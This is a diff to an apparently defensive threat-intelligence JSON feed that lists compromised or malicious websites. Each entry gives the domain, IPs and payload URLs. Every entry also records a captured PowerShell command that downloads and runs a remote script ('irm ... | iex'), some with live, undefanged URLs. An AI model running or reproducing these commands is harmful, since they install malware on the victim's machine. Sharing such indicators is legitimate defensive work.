@@ -1,5 +1,28 @@
 [
   {
+    "UrlDomain": "arabic-repetitor.ru",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://168.100.11.253:8443/api/1/download.ps1"
+    ],
+    "IP": [
+      "168.100.11.253",
+      "87.236.16.177"
+    ],
+    "Related": [
+      {
+        "IP": "168.100.11.253",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" Ctrl + V...",
+    "ResolvedDownloadUrl": [
+      "https://168.100.11.253:8443/api/1/download.ps1"
+    ],
+    "ReportId": "cmxmkhy4a050l0oml1dkzew12",
+    "ScannedAt": "2026-12-14T01:01:52.549000+00:00"
+  },
+  {
     "UrlDomain": "ec2-18-208-215-155.compute-1.amazonaws.com",
     "DeliveryUrl": [
       "workbrfr.com",
@@ -18603,64 +18626,5 @@
     ],
     "ReportId": "cmx2lspd40n7t0omlnap8j912",
     "ScannedAt": "2026-11-30T01:42:50.558000+00:00"
-  },
-  {
-    "UrlDomain": "www.belloverde.it",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/nFYFCWit2w1zXKc-=345fb593a3d347ed"
-    ],
-    "IP": [
-      "89.46.110.43"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/nFYFCWit2w1zXKc-=345fb593a3d347ed' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/nFYFCWit2w1zXKc-=345fb593a3d347ed"
-    ],
-    "ReportId": "cmx2ksq9l0lyz0omlpbjn3lsf",
-    "ScannedAt": "2026-11-30T01:14:52.063000+00:00"
-  },
-  {
-    "UrlDomain": "www.svdetectiveagency.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "89.46.109.68"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx2k94sx0lbd0omlwa6q6lob",
-    "ScannedAt": "2026-11-30T00:59:37.745000+00:00"
-  },
-  {
-    "UrlDomain": "www.reinaweddingevents.it",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "89.46.109.23"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx2k8bmz0l9w0omlcwc5sdql",
-    "ScannedAt": "2026-11-30T00:58:59.981000+00:00"
   }
 ]
